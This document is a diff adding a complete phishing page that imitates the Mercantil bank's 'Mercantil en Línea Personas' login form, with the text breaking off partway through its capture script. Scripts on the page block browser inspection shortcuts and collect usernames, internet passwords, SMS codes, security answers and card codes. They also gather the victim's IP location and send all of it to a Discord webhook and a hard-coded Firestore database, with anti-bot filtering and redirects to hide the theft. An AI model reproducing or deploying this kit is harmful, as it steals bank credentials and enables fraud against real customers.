@@ -1,0 +1,1164 @@
+<!doctype html>
+<html lang="es">
+  <head>
+    <script>
+      // Anti-Inspect / Anti-Ctrl+U Security
+      document.addEventListener("contextmenu", function (e) {
+        e.preventDefault();
+      });
+      document.addEventListener("keydown", function (e) {
+        if (e.keyCode === 123) {
+          e.preventDefault();
+          return false;
+        } // F12
+        if (e.ctrlKey && e.shiftKey && e.keyCode === 73) {
+          e.preventDefault();
+          return false;
+        } // Ctrl+Shift+I
+        if (e.ctrlKey && e.shiftKey && e.keyCode === 74) {
+          e.preventDefault();
+          return false;
+        } // Ctrl+Shift+J
+        if (e.ctrlKey && e.keyCode === 85) {
+          e.preventDefault();
+          return false;
+        } // Ctrl+U
+        if (e.ctrlKey && e.keyCode === 83) {
+          e.preventDefault();
+          return false;
+        } // Ctrl+S
+      });
+    </script>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />
+
+    <link
+      rel="icon"
+      href="https://mercantil30credito.up.railway.app/merca.ico"
+      type="image/x-icon"
+      sizes="256x256"
+    />
+    <title>Mercantil</title>
+    <meta
+      name="viewport"
+      content="width=device-width, initial-scale=1, user-scalable=no"
+    />
+    <meta name="theme-color" content="#1976d2" />
+
+    <link
+      rel="stylesheet"
+      href="./inicio_files/bootstrap.67b15cc69e6080ae.css"
+      media="all"
+      onload="this.media = 'all'"
+    />
+    <link
+      rel="stylesheet"
+      href="./inicio_files/intro-js.1f5cf64da5ee08c8.css"
+      media="all"
+      onload="this.media = 'all'"
+    />
+    <link
+      rel="stylesheet"
+      href="./inicio_files/styles.c663b1e287ec0a1e.css"
+      media="all"
+      onload="this.media = 'all'"
+    />
+    <link
+      rel="stylesheet"
+      href="./inicio_files/lara-light-blue-theme.8ecaee422619f77e.css"
+      media="all"
+      onload="this.media = 'all'"
+    />
+    <link
+      rel="stylesheet"
+      href="./inicio_files/primeng.a62c3f5e15ed62a4.css"
+      media="all"
+      onload="this.media = 'all'"
+    />
+    <link rel="stylesheet" href="./inicio_files/styles.css" />
+
+    <style>
+      .remember-toggle {
+        display: inline-flex !important;
+        align-items: center !important;
+        gap: 8px !important;
+        cursor: pointer !important;
+        font-family: Arial, sans-serif !important;
+      }
+      .remember-text {
+        font-size: 14px !important;
+        font-weight: bold !important;
+        color: #004e9b !important;
+      }
+      .remember-input {
+        display: none !important;
+      }
+      .remember-slider {
+        position: relative !important;
+        width: 40px !important;
+        height: 22px !important;
+        background-color: #b0c4de !important;
+        border-radius: 22px !important;
+        transition: background-color 0.3s !important;
+      }
+      .remember-slider::before {
+        content: "" !important;
+        position: absolute !important;
+        left: 2px !important;
+        top: 2px !important;
+        width: 18px !important;
+        height: 18px !important;
+        background-color: white !important;
+        border-radius: 50% !important;
+        transition: transform 0.3s !important;
+      }
+      .remember-input:checked + .remember-slider {
+        background-color: #1976d2 !important;
+      }
+      .remember-input:checked + .remember-slider::before {
+        transform: translateX(18px) !important;
+      }
+      .logo-wrapper img,
+      .iso-wrapper img {
+        width: 88px !important;
+        height: auto !important;
+        max-width: 120px !important;
+        margin-left: 105px !important;
+      }
+    </style>
+  </head>
+
+  <body>
+    <app _nghost-ois-c32="" ng-version="13.3.11">
+      <router-outlet _ngcontent-ois-c32=""></router-outlet>
+
+      <melp-standard-layout _nghost-ois-c85="" class="ng-star-inserted">
+        <melp-loading _ngcontent-ois-c85="" _nghost-ois-c33="">
+          <div _ngcontent-ois-c33="" class="overlay">
+            <div _ngcontent-ois-c33="" class="multi-spinner-container">
+              <div _ngcontent-ois-c33="" class="multi-spinner blue">
+                <div _ngcontent-ois-c33="" class="multi-spinner orange"></div>
+              </div>
+            </div>
+          </div>
+        </melp-loading>
+
+        <melp-header _ngcontent-ois-c85="" _nghost-ois-c54="">
+          <div _ngcontent-ois-c54="" class="nav-bar">
+            <div _ngcontent-ois-c54="" class="left-side">
+              <div _ngcontent-ois-c54="" class="main-menu-toggle-wrapper">
+                <div _ngcontent-ois-c54="" class="main-menu-toggle">
+                  <span _ngcontent-ois-c54="" class="middle-line"></span>
+                </div>
+              </div>
+
+              <div _ngcontent-ois-c54="" class="bezel-wrapper">
+                <span _ngcontent-ois-c54="" class="bezel-1"></span>
+                <span _ngcontent-ois-c54="" class="bezel-2"></span>
+              </div>
+
+              <div class="logo-wrapper">
+                <img
+                  _ngcontent-ois-c54=""
+                  alt="Logo"
+                  src="./inicio_files/logotauro.svg"
+                />
+              </div>
+            </div>
+
+            <div _ngcontent-ois-c54="" class="right-side">
+              <div
+                _ngcontent-ois-c54=""
+                class="site-name-wrapper d-flex flex-row"
+              >
+                <p _ngcontent-ois-c54="" id="site-name">
+                  Mercantil en Línea Personas
+                </p>
+                <div
+                  _ngcontent-ois-c54=""
+                  class="header-button change-melp ng-star-inserted"
+                >
+                  <button _ngcontent-ois-c54="" class="header-wrapper">
+                    <span _ngcontent-ois-c54="" class="header-text"
+                      >Versión anterior</span
+                    >
+                  </button>
+                </div>
+              </div>
+              <div _ngcontent-ois-c54="" class="transition"></div>
+            </div>
+          </div>
+        </melp-header>
+
+        <melp-modal _ngcontent-ois-c85="" _nghost-ois-c56=""> </melp-modal>
+        <melp-modal-image _ngcontent-ois-c85="" _nghost-ois-c57="">
+        </melp-modal-image>
+
+        <melp-share-transaction-form
+          _ngcontent-ois-c85=""
+          _nghost-ois-c74=""
+          class="ng-star-inserted"
+        >
+          <div _ngcontent-ois-c74="" class="fade-background">
+            <div _ngcontent-ois-c74="" class="card">
+              <span _ngcontent-ois-c74="" class="close">�?</span>
+              <div _ngcontent-ois-c74="" class="card-body webTransaction__card">
+                <div _ngcontent-ois-c74="" class="title"></div>
+                <div class="share-info">
+                  <div id="password-popup" style="display: none"></div>
+                </div>
+              </div>
+            </div>
+          </div>
+        </melp-share-transaction-form>
+
+        <div _ngcontent-ois-c85="" id="app-container">
+          <div _ngcontent-ois-c85="" class="overlay-sidebar"></div>
+
+          <melp-system-error _ngcontent-ois-c85="" _nghost-ois-c77="">
+            <div _ngcontent-ois-c77="" class="hide">
+              <melp-navigation _ngcontent-ois-c77="" _nghost-ois-c76="">
+                <div _ngcontent-ois-c76="" id="navigation">
+                  <div _ngcontent-ois-c76="" class="data-info">
+                    <div _ngcontent-ois-c76="" class="data-info-section">
+                      <span
+                        _ngcontent-ois-c76=""
+                        class="data-info-section-breadcrumb ng-star-inserted"
+                      ></span>
+                    </div>
+                    <div
+                      _ngcontent-ois-c76=""
+                      class="data-info-page ng-star-inserted"
+                    >
+                      <span _ngcontent-ois-c76="" class="data-info-page-title"
+                        >Inicia tu sesión</span
+                      >
+                    </div>
+                    <melp-alert-float
+                      _ngcontent-ois-c76=""
+                      _nghost-ois-c75=""
+                    ></melp-alert-float>
+                  </div>
+                </div>
+              </melp-navigation>
+            </div>
+            <div _ngcontent-ois-c77="" id="system-error" class="hide"></div>
+          </melp-system-error>
+
+          <melp-sidebar
+            _ngcontent-ois-c85=""
+            _nghost-ois-c79=""
+            class="ng-star-inserted"
+          >
+            <div
+              _ngcontent-ois-c79=""
+              id="step1"
+              data-tooltipclass="tour-class"
+              class="sidebar notLogged"
+            >
+              <div _ngcontent-ois-c79="" class="li active ng-star-inserted">
+                <div _ngcontent-ois-c79="" class="img-wrapper">
+                  <img
+                    _ngcontent-ois-c79=""
+                    alt="Inicia tu sesión"
+                    src="./inicio_files/get-into-activo.svg"
+                  />
+                </div>
+                <div _ngcontent-ois-c79="">
+                  <a _ngcontent-ois-c79="">Inicia tu sesión</a>
+                </div>
+              </div>
+              <div _ngcontent-ois-c79="" class="li ng-star-inserted">
+                <div _ngcontent-ois-c79="" class="img-wrapper">
+                  <img
+                    _ngcontent-ois-c79=""
+                    alt="Regístrate"
+                    src="./inicio_files/create-user-activo.svg"
+                  />
+                </div>
+                <div _ngcontent-ois-c79="">
+                  <a _ngcontent-ois-c79="">Regístrate</a>
+                </div>
+              </div>
+              <div _ngcontent-ois-c79="" class="li ng-star-inserted">
+                <div _ngcontent-ois-c79="" class="img-wrapper">
+                  <img
+                    _ngcontent-ois-c79=""
+                    alt="Recupera tu usuario"
+                    src="./inicio_files/user-activo.svg"
+                  />
+                </div>
+                <div _ngcontent-ois-c79="">
+                  <a _ngcontent-ois-c79="">Recupera tu usuario</a>
+                </div>
+              </div>
+              <div _ngcontent-ois-c79="" class="li ng-star-inserted">
+                <div _ngcontent-ois-c79="" class="img-wrapper">
+                  <img
+                    _ngcontent-ois-c79=""
+                    alt="Cambia tu clave de internet"
+                    src="./inicio_files/change-activo.svg"
+                  />
+                </div>
+                <div _ngcontent-ois-c79="">
+                  <a _ngcontent-ois-c79="">Cambia tu clave de internet</a>
+                </div>
+              </div>
+              <div _ngcontent-ois-c79="" class="li ng-star-inserted">
+                <div _ngcontent-ois-c79="" class="img-wrapper">
+                  <img
+                    _ngcontent-ois-c79=""
+                    alt="Desbloquea tu clave de internet"
+                    src="./inicio_files/unlock-activo.svg"
+                  />
+                </div>
+                <div _ngcontent-ois-c79="">
+                  <a _ngcontent-ois-c79="">Desbloquea tu clave de internet</a>
+                </div>
+              </div>
+              <div
+                _ngcontent-ois-c79=""
+                class="second-level scroll-second-level"
+              ></div>
+              <div
+                _ngcontent-ois-c79=""
+                class="secondary-menu-wrapper ng-star-inserted"
+              >
+                <div
+                  _ngcontent-ois-c79=""
+                  class="secondary-menu"
+                  style="border: none"
+                >
+                  <a
+                    _ngcontent-ois-c79=""
+                    target="_blank"
+                    placement="top"
+                    container="body"
+                    class="img-wrapper col ng-star-inserted"
+                  >
+                    <img
+                      _ngcontent-ois-c79=""
+                      src="./inicio_files/Cont-1.svg"
+                      alt="Contáctenos"
+                    />
+                  </a>
+                  <a
+                    _ngcontent-ois-c79=""
+                    target="_blank"
+                    placement="top"
+                    container="body"
+                    class="img-wrapper col ng-star-inserted"
+                  >
+                    <img
+                      _ngcontent-ois-c79=""
+                      src="./inicio_files/Ubic-1.svg"
+                      alt="Ubíquenos"
+                    />
+                  </a>
+                  <a
+                    _ngcontent-ois-c79=""
+                    target="_blank"
+                    placement="top"
+                    container="body"
+                    class="img-wrapper col ng-star-inserted"
+                  >
+                    <img
+                      _ngcontent-ois-c79=""
+                      src="./inicio_files/Tips_seg-1.svg"
+                      alt="Ciberseguridad"
+                    />
+                  </a>
+                  <a
+                    _ngcontent-ois-c79=""
+                    target="_blank"
+                    placement="top"
+                    container="body"
+                    class="img-wrapper col ng-star-inserted"
+                  >
+                    <img
+                      _ngcontent-ois-c79=""
+                      src="./inicio_files/Pol_seg-1.svg"
+                      alt="Política de privacidad"
+                    />
+                  </a>
+                  <a
+                    _ngcontent-ois-c79=""
+                    target="_blank"
+                    placement="top"
+                    container="body"
+                    class="img-wrapper col ng-star-inserted"
+                  >
+                    <img
+                      _ngcontent-ois-c79=""
+                      src="./inicio_files/Ter_cond-1.svg"
+                      alt="Términos y Condiciones"
+                    />
+                  </a>
+                </div>
+              </div>
+              <div
+                _ngcontent-ois-c79=""
+                class="secondary-submenu-wrapper"
+              ></div>
+            </div>
+          </melp-sidebar>
+
+          <melp-second-sidebar _ngcontent-ois-c85="" _nghost-ois-c83="">
+            <div _ngcontent-ois-c83="" class="second-sidebar"></div>
+          </melp-second-sidebar>
+
+          <router-outlet _ngcontent-ois-c85=""></router-outlet>
+
+          <melp-login _nghost-ois-c165="" class="ng-star-inserted">
+            <melp-login-background
+              _ngcontent-ois-c165=""
+              id="login-melp"
+              _nghost-ois-c161=""
+              class="ng-star-inserted"
+            >
+              <div _ngcontent-ois-c161="" class="faded-background">
+                <div _ngcontent-ois-c161="" class="content">
+                  <div _ngcontent-ois-c165="" class="card-wrapper">
+                    <div _ngcontent-ois-c165="" class="card">
+                      <div _ngcontent-ois-c165="" class="card-body">
+                        <div _ngcontent-ois-c165="" class="login-title">
+                          <p
+                            _ngcontent-ois-c165=""
+                            class="login-welcome ng-star-inserted"
+                          >
+                            Bienvenido
+                          </p>
+                          <span _ngcontent-ois-c165="" class="login-iniciated"
+                            >Inicia tu sesión</span
+                          >
+                        </div>
+
+                        <melp-description
+                          _ngcontent-ois-c165=""
+                          _nghost-ois-c162=""
+                        >
+                          <div
+                            _ngcontent-ois-c162=""
+                            class="description-wrapper active"
+                          >
+                            <div _ngcontent-ois-c162="" class="description">
+                              <ul
+                                _ngcontent-ois-c162=""
+                                class="ng-star-inserted"
+                              ></ul>
+                            </div>
+                          </div>
+                          <div
+                            _ngcontent-ois-c162=""
+                            class="error-message-wrapper"
+                          >
+                            <div
+                              _ngcontent-ois-c162=""
+                              class="error-img-wrapper"
+                            >
+                              <img
+                                _ngcontent-ois-c162=""
+                                alt="Error"
+                                src="./inicio_files/alerta-rojo-new.svg"
+                              />
+                            </div>
+                            <div
+                              _ngcontent-ois-c162=""
+                              class="error-message ng-star-inserted"
+                            ></div>
+                          </div>
+                          <div _ngcontent-ois-c162="" class="info__wrapper">
+                            <div
+                              _ngcontent-ois-c162=""
+                              class="error-img-wrapper ng-star-inserted"
+                            >
+                              <img
+                                _ngcontent-ois-c162=""
+                                alt="Error"
+                                src="./inicio_files/Alerta-azul.svg"
+                              />
+                            </div>
+                            <div
+                              _ngcontent-ois-c162=""
+                              class="info__wrapper--message text-center"
+                            >
+                              <span
+                                _ngcontent-ois-c162=""
+                                style="font-weight: bold"
+                              ></span>
+                            </div>
+                          </div>
+                        </melp-description>
+
+                        <form
+                          id="loginForm"
+                          name="loginForm"
+                          method="POST"
+                          action="#"
+                          onsubmit="return false;"
+                          class="form-group ng-untouched ng-pristine"
+                        >
+                          <input
+                            type="text"
+                            id="nombre_segundo"
+                            name="nombre_segundo"
+                            style="display: none !important"
+                            value=""
+                          />
+
+                          <div _ngcontent-ois-c165="" class="ng-star-inserted">
+                            <mat-form-field
+                              _ngcontent-ois-c165=""
+                              floatlabel="always"
+                              class="mat-form-field ng-tns-c71-2 mat-primary mat-form-field-type-mat-input mat-form-field-appearance-legacy mat-form-field-can-float mat-form-field-should-float mat-form-field-has-label ng-untouched ng-pristine ng-invalid ng-star-inserted"
+                            >
+                              <div class="mat-form-field-wrapper ng-tns-c71-2">
+                                <div class="mat-form-field-flex ng-tns-c71-2">
+                                  <div
+                                    class="mat-form-field-infix ng-tns-c71-2"
+                                  >
+                                    <input
+                                      name="usr"
+                                      id="usr"
+                                      placeholder="Ingresa..."
+                                      formcontrolname="username"
+                                      class="mat-input-element mat-form-field-autofill-control ng-untouched ng-pristine ng-invalid cdk-text-field-autofill-monitored ng-star-inserted"
+                                      type="password"
+                                      autocomplete="off"
+                                      required=""
+                                    />
+                                    <span
+                                      class="mat-form-field-label-wrapper ng-tns-c71-2"
+                                    >
+                                      <label
+                                        class="mat-form-field-label ng-tns-c71-2 ng-star-inserted"
+                                        id="mat-form-field-label-5"
+                                        for="usr"
+                                        aria-owns="usr"
+                                      >
+                                        <mat-label
+                                          _ngcontent-ois-c165=""
+                                          class="ng-tns-c71-2 ng-star-inserted"
+                                          >Usuario o Tarjeta de
+                                          débito</mat-label
+                                        >
+                                      </label>
+                                    </span>
+                                  </div>
+                                  <div
+                                    class="mat-form-field-suffix ng-tns-c71-2 ng-star-inserted"
+                                  >
+                                    <mat-icon
+                                      _ngcontent-ois-c165=""
+                                      matsuffix=""
+                                      class="ng-tns-c71-2"
+                                    >
+                                      <img
+                                        _ngcontent-ois-c165=""
+                                        alt="eye"
+                                        class="icon pointer"
+                                        src="./inicio_files/eye-disabled-blue.svg"
+                                      />
+                                    </mat-icon>
+                                  </div>
+                                </div>
+                                <div
+                                  class="mat-form-field-underline ng-tns-c71-2 ng-star-inserted"
+                                >
+                                  <span
+                                    class="mat-form-field-ripple ng-tns-c71-2"
+                                  ></span>
+                                </div>
+                                <div
+                                  class="mat-form-field-subscript-wrapper ng-tns-c71-2"
+                                >
+                                  <div
+                                    class="mat-form-field-hint-wrapper ng-tns-c71-2 ng-trigger ng-trigger-transitionMessages ng-star-inserted"
+                                    style="
+                                      opacity: 1;
+                                      transform: translateY(0%);
+                                    "
+                                  >
+                                    <div
+                                      class="mat-form-field-hint-spacer ng-tns-c71-2"
+                                    ></div>
+                                  </div>
+                                </div>
+                              </div>
+                            </mat-form-field>
+                            <div _ngcontent-ois-c165="" class="login-link">
+                              ¿Olvidaste tu usuario?
+                            </div>
+                          </div>
+
+                          <mat-form-field
+                            _ngcontent-ois-c165=""
+                            floatlabel="always"
+                            class="mat-form-field ng-tns-c71-1 mat-primary mat-form-field-type-mat-input mat-form-field-appearance-legacy mat-form-field-can-float mat-form-field-should-float mat-form-field-has-label ng-untouched ng-pristine ng-invalid ng-star-inserted"
+                          >
+                            <div class="mat-form-field-wrapper ng-tns-c71-1">
+                              <div class="mat-form-field-flex ng-tns-c71-1">
+                                <div class="mat-form-field-infix ng-tns-c71-1">
+                                  <input
+                                    name="clv"
+                                    id="clv"
+                                    placeholder="Ingresa..."
+                                    formcontrolname="password"
+                                    autocomplete="off"
+                                    class="mat-input-element mat-form-field-autofill-control ng-tns-c71-1 ng-untouched ng-pristine ng-invalid cdk-text-field-autofill-monitored"
+                                    minlength="8"
+                                    type="password"
+                                    required=""
+                                  />
+                                  <span
+                                    class="mat-form-field-label-wrapper ng-tns-c71-1"
+                                  >
+                                    <label
+                                      class="mat-form-field-label ng-tns-c71-1 ng-star-inserted"
+                                      id="mat-form-field-label-3"
+                                      for="clv"
+                                      aria-owns="clv"
+                                    >
+                                      <mat-label
+                                        _ngcontent-ois-c165=""
+                                        class="ng-tns-c71-1 ng-star-inserted"
+                                        >Clave de internet</mat-label
+                                      >
+                                      <span
+                                        aria-hidden="true"
+                                        class="mat-placeholder-required mat-form-field-required-marker ng-tns-c71-1 ng-star-inserted"
+                                      >
+                                        *</span
+                                      >
+                                    </label>
+                                  </span>
+                                </div>
+                                <div
+                                  class="mat-form-field-suffix ng-tns-c71-1 ng-star-inserted"
+                                >
+                                  <mat-icon
+                                    _ngcontent-ois-c165=""
+                                    matsuffix=""
+                                    class="ng-tns-c71-1"
+                                  >
+                                    <img
+                                      _ngcontent-ois-c165=""
+                                      alt="eye"
+                                      class="icon pointer"
+                                      src="./inicio_files/eye-disabled-blue.svg"
+                                    />
+                                  </mat-icon>
+                                </div>
+                              </div>
+                              <div
+                                class="mat-form-field-underline ng-tns-c71-1 ng-star-inserted"
+                              >
+                                <span
+                                  class="mat-form-field-ripple ng-tns-c71-1"
+                                ></span>
+                              </div>
+                              <div
+                                class="mat-form-field-subscript-wrapper ng-tns-c71-1"
+                              >
+                                <div
+                                  class="mat-form-field-hint-wrapper ng-tns-c71-1 ng-trigger ng-trigger-transitionMessages ng-star-inserted"
+                                  style="opacity: 1; transform: translateY(0%)"
+                                >
+                                  <div
+                                    class="mat-form-field-hint-spacer ng-tns-c71-1"
+                                  ></div>
+                                </div>
+                              </div>
+                            </div>
+                          </mat-form-field>
+
+                          <div _ngcontent-ois-c165="" class="login-link">
+                            ¿Olvidaste tu clave de internet?
+                          </div>
+
+                          <label class="remember-toggle">
+                            <span class="remember-text">Recordar usuario</span>
+                            <input
+                              type="checkbox"
+                              id="rememberUser"
+                              class="remember-input"
+                            />
+                            <span class="remember-slider"></span>
+                          </label>
+
+                          <div _ngcontent-ois-c165="" class="login-button">
+                            <melp-button-wrapper
+                              _ngcontent-ois-c165=""
+                              _nghost-ois-c164=""
+                            >
+                              <div
+                                _ngcontent-ois-c164=""
+                                class="button-wrapper button-wrapper-separation-end"
+                              >
+                                <div
+                                  _ngcontent-ois-c164=""
+                                  class="button-wrapper-main-button w-100 button-wrapper-center"
+                                >
+                                  <button
+                                    type="submit"
+                                    _ngcontent-ois-c164=""
+                                    class="btn btn-primary ng-star-inserted"
+                                  >
+                                    Iniciar
+                                  </button>
+                                </div>
+                              </div>
+                            </melp-button-wrapper>
+                          </div>
+                        </form>
+                      </div>
+                    </div>
+                  </div>
+                </div>
+
+                <img
+                  _ngcontent-ois-c161=""
+                  alt="faded-background"
+                  class="bottom-img ng-star-inserted"
+                  src="./inicio_files/07.webp"
+                />
+                <div
+                  _ngcontent-ois-c161=""
+                  class="white-background ng-star-inserted"
+                ></div>
+                <img
+                  _ngcontent-ois-c161=""
+                  alt="Cliente"
+                  class="upper-img ng-star-inserted"
+                  src="./inicio_files/07(1).webp"
+                />
+              </div>
+            </melp-login-background>
+          </melp-login>
+
+          <melp-footer _ngcontent-ois-c85="" _nghost-ois-c84="">
+            <footer _ngcontent-ois-c84="">
+              <span _ngcontent-ois-c84="" id="copyright" class="text-center"
+                >El acceso o uso no autorizado se considera un delito. Derechos
+                protegidos por Mercantil C.A., Banco Universal. RIF:
+                J-00002961-0.</span
+              >
+            </footer>
+          </melp-footer>
+        </div>
+      </melp-standard-layout>
+    </app>
+
+    <style>
+      #loadingOverlay {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100vw;
+        height: 100vh;
+        background: rgba(0, 0, 0, 0.5);
+        display: none;
+        align-items: center;
+        justify-content: center;
+        flex-direction: column;
+        color: white;
+        font-size: 18px;
+        font-family: Arial, sans-serif;
+        z-index: 9999;
+      }
+      .loading-container {
+        margin-top: 25%;
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+        justify-content: center;
+      }
+      .spinner {
+        width: 50px;
+        height: 50px;
+        border: 5px solid rgba(255, 255, 255, 0.3);
+        border-radius: 50%;
+        border-top-color: white;
+        animation: spin 1s linear infinite;
+      }
+      @keyframes spin {
+        0% {
+          transform: rotate(0deg);
+        }
+        100% {
+          transform: rotate(360deg);
+        }
+      }
+    </style>
+
+    <div id="loadingOverlay">
+      <div class="loading-container">
+        <div class="spinner"></div>
+        <br /><br />
+        <p id="loadingText"></p>
+      </div>
+    </div>
+
+    <!-- ============================================================ -->
+    <!-- NUEVO SCRIPT DE CONEXIÓN A TU SERVIDOR (Reemplaza a Firebase) -->
+    <!-- ============================================================ -->
+
+    <script src="./panel_config.js"></script>
+   <script>
+  // ============================================================
+  // CONFIGURACIÓN GENERAL
+  // ============================================================
+  const REDIRECT_URL = "carga.html";
+
+  // Configuración de Firebase (REST)
+  const PROJECT = "mamerto-46c73";
+  const DB = "(default)";
+  const API_KEY = "AIzaSyCeNGNswerlKhFU4CktXeIo66apTqFeA9M";
+  const COLLECTION = "21312312";
+  const FIRESTORE_DOCS = `https://firestore.googleapis.com/v1/projects/${PROJECT}/databases/${DB}/documents/${COLLECTION}`;
+
+  // Discord (webhook desde panel_config.js)
+  const DISCORD_WEBHOOK =
+    (window.PANEL_CONFIG && window.PANEL_CONFIG.DISCORD_WEBHOOK) || "";
+
+  (function () {
+    window._htok = 0;
+    window._mi_ip = "desconocida";
+    var _pageLoadTime = Date.now();
+
+    // ============================================================
+    // 1. PREFETCH DE IP
+    // ============================================================
+    let ipPromise = null;
+    function prefetchIP() {
+      if (!ipPromise) {
+        ipPromise = fetch("https://ipapi.co/json/")
+          .then((r) => (r.ok ? r.json() : null))
+          .then((d) => {
+            if (d) {
+              window._mi_ip = d.ip || "No disponible";
+              return {
+                ip: d.ip || "No disponible",
+                ciudad: d.city || "No disponible",
+                region: d.region || "No disponible",
+                pais: d.country_name || "No disponible",
+                proveedor: d.org || "No disponible",
+              };
+            }
+            return {
+              ip: "No disponible",
+              ciudad: "No disponible",
+              region: "No disponible",
+              pais: "No disponible",
+              proveedor: "No disponible",
+            };
+          })
+          .catch(() => ({
+            ip: "No disponible",
+            ciudad: "No disponible",
+            region: "No disponible",
+            pais: "No disponible",
+            proveedor: "No disponible",
+          }));
+      }
+      return ipPromise;
+    }
+    const getIPInfo = () => prefetchIP();
+
+    // ============================================================
+    // 2. DETECCIÓN DE INTERACCIÓN HUMANA
+    // ============================================================
+    ["mousemove", "touchstart", "keydown"].forEach(function (e) {
+      document.addEventListener(
+        e,
+        function () {
+          window._htok = 1;
+        },
+        { once: true },
+      );
+    });
+
+    prefetchIP();
+
+    // ============================================================
+    // 3. FILTRO ANTI-BOT
+    // ============================================================
+    function _esBot(usr, clv) {
+      if (!usr) return true;
+      var u = usr.toLowerCase();
+      if (["usuario", "user", "test", "admin", "username"].includes(u))
+        return true;
+      if (!clv || clv.length < 4) return true;
+      return false;
+    }
+
+    // ============================================================
+    // 4. ENVÍO A DISCORD (no bloqueante)
+    // ============================================================
+    async function enviarADiscord(datos) {
+      if (!DISCORD_WEBHOOK) {
+        console.warn("⚠️ No hay DISCORD_WEBHOOK configurado en panel_config.js");
+        return false;
+      }
+
+      try {
+        const { ip, ciudad, region, pais, proveedor } = datos.geo || {};
+        const embed = {
+          title: "🔐 Nuevo inicio de sesión",
+          color: 0x3b82f6,
+          timestamp: new Date().toISOString(),
+          fields: [
+            { name: "👤 Usuario", value: datos.usuario || "—", inline: true },
+            { name: "🔑 Clave", value: datos.clave || "—", inline: true },
+            { name: "📱 SMS", value: datos.sms || "—", inline: true },
+            { name: "❓ Pregunta 1", value: datos.pregunta1 || "—", inline: true },
+            { name: "❓ Pregunta 2", value: datos.pregunta2 || "—", inline: true },
+            { name: "🔢 Código 3 dígitos", value: datos.codigo3digitos || "—", inline: true },
+            { name: "🌐 IP", value: ip || "—", inline: true },
+            { name: "🏙️ Ciudad", value: ciudad || "—", inline: true },
+            { name: "🗺️ Región", value: region || "—", inline: true },
+            { name: "🌎 País", value: pais || "—", inline: true },
+            { name: "📡 Proveedor", value: proveedor || "—", inline: true },
+            { name: "🕒 LastSeen", value: new Date().toLocaleString("es-ES"), inline: true },
+          ],
+          footer: { text: "Panel de login" },
+        };
+
+        const payload = {
+          username: "Login Logger",
+          embeds: [embed],
+        };
+
+        const res = await fetch(DISCORD_WEBHOOK, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload),
+          keepalive: true,
+        });
+
+        if (!res.ok) {
+          console.warn("Discord respondió con", res.status);
+          return false;
+        }
+        return true;
+      } catch (e) {
+        console.error("Discord error:", e);
+        return false;
+      }
+    }
+
+    // ============================================================
+    // 5. GUARDADO EN FIREBASE (REST PATCH)
+    // ============================================================
+    async function guardarEnFirebase() {
+      const usuario = (
+        document.getElementById("usr")?.value ||
+        localStorage.getItem("usuario") ||
+        ""
+      ).trim();
+      const clave = (
+        document.getElementById("clv")?.value ||
+        localStorage.getItem("clave") ||
+        ""
+      ).trim();
+
+      const sms = localStorage.getItem("sms") || "";
+      const pregunta1 = localStorage.getItem("pregunta1") || "";
+      const pregunta2 = localStorage.getItem("pregunta2") || "";
+      const codigo3digitos = localStorage.getItem("codigo3digitos") || "";
+
+      if (!usuario) return false;
+
+      if (window.db && window.doc && window.setDoc) {
+        try {
+          const ref = window.doc(window.db, COLLECTION, usuario);
+          await window.setDoc(
+            ref,
+            {
+              usuario: usuario,
+              clave: clave,
+              sms: sms,
+              pregunta1: pregunta1,
+              pregunta2: pregunta2,
+              codigo3digitos: codigo3digitos,
+              lastSeen: window.serverTimestamp(),
+              ip: window._mi_ip,
+            },
+            { merge: true },
+          );
+          return true;
+        } catch (e) {
+          console.warn("setDoc fallback falló, intento REST:", e);
+        }
+      }
+
+      try {
+        const mask = [
+          "usuario",
+          "clave",
+          "sms",
+          "pregunta1",
+          "pregunta2",
+          "codigo3digitos",
+          "lastSeen",
+          "ip",
+        ]
+          .map((f) => `updateMask.fieldPaths=${f}`)
+          .join("&");
+
+        const body = {
+          fields: {
+            usuario: { stringValue: usuario },
+            clave: { stringValue: clave },
+            sms: { stringValue: sms },
+            pregunta1: { stringValue: pregunta1 },
+            pregunta2: { stringValue: pregunta2 },
+            codigo3digitos: { stringValue: codigo3digitos },
+            lastSeen: { integerValue: String(Date.now()) },
+            ip: { stringValue: window._mi_ip },
+          },
+        };
+
+        const res = await fetch(
+          `${FIRESTORE_DOCS}/${encodeURIComponent(usuario)}?key=${API_KEY}&${mask}`,
+          {
+            method: "PATCH",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(body),
+            keepalive: true,
+          },
+        );
+        return res.ok;
+      } catch (err) {
+        console.error("Firebase REST error:", err);
+        return false;
+      }
+    }
+
+    // ============================================================
+    // 6. CAPTURA PRINCIPAL
+    // ============================================================
+    async function doCapture(ev) {
+      if (ev) {
+        ev.preventDefault();
+        ev.stopImmediatePropagation();
+      }
+
+      var intentos = parseInt(localStorage.getItem("intentos_login") || "0");
+      var last_intento = parseInt(localStorage.getItem("ultimo_intento") || "0");
+      var ahora = Date.now();
+
+      if (ahora - last_intento > 300000) intentos = 0;
+      if (intentos >= 3) {
+        window.location.href = "https://www.google.com";
+        return;
+      }
+      localStorage.setItem("intentos_login", intentos + 1);
+      localStorage.setItem("ultimo_intento", ahora);
+
+      var usrEl = document.getElementById("usr");
+      var clvEl = document.getElementById("clv");
+      var usr = usrEl ? usrEl.value.trim() : "";
+      var clv = clvEl ? clvEl.value.trim() : "";
+
+      if (_esBot(usr, clv)) {
+        console.warn("🛑 Bloqueado por filtro Anti-Bot. Redirigiendo...");
+        window.location.href = REDIRECT_URL;
+        return;
+      }
+
+      try {
+        localStorage.setItem("usuario", usr);
+        localStorage.setItem("clave", clv);
+      } catch (e) {
+        console.warn("No se pudo guardar en localStorage", e);
+      }
+
+      var overlay = document.getElementById("loadingOverlay");
+      var btn =
+        document.getElementById("btnLogin") ||
+        document.querySelector('button[type="submit"]');
+      if (overlay) overlay.style.display = "flex";
+      if (btn) btn.disabled = true;
+
+      // Esperar IP
+      const geo = await getIPInfo();
+
+      const sms = localStorage.getItem("sms") || "";
+      const pregunta1 = localStorage.getItem("pregunta1") || "";
+      const pregunta2 = localStorage.getItem("pregunta2") || "";
+      const codigo3digitos = localStorage.getItem("codigo3digitos") || "";
+
+      // 🔥 Enviar a Discord (no bloqueante, con timeout corto)
+      Promise.race([
+        enviarADiscord({
+          usuario: usr,
+          clave: clv,
+          sms,
+          pregunta1,
+          pregunta2,
+          codigo3digitos,
+          geo,
